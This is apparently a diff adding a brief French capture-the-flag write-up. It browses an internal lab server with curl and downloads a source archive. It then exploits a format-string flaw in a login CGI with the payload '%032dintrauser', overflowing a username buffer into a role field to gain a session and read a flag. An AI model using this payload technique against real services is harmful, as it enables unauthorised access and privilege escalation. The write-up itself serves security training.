@@ -1,0 +1,26 @@
+curl localhost
+curl http://internal.ecorp.epi/files/
+
+on voit un fichier intranet.zip
+
+curl http://internal.ecorp.epi/files/intranet.zip --output intranet.zip
+unzip intranet.zip
+
+dans le code source on trouve index.php et dashboard.php
+
+dans cgi-login : sprintf(locals.username, buffer) sans format specifier
+  -> vulnerabilite format string
+
+username[32] et role[64] en memoire. Plus de 32 chars avec un format specifier on deborde dans role
+
+payload: %032d genere 32 caracteres de padding (le nombre formate en 32 digits)
+suivi de "intrauser" qui deborde dans le buffer role
+
+curl -X POST 'http://internal.ecorp.epi/' \
+  --data-urlencode 'username=%032dintrauser' \
+  -c /tmp/cookies.txt
+
+le cgi-login retourne "intrauser" comme role -> session connectee
+on est redirige vers dashboard.php
+
+dans dashboard.php on trouve le flag dans un commentaire HTML
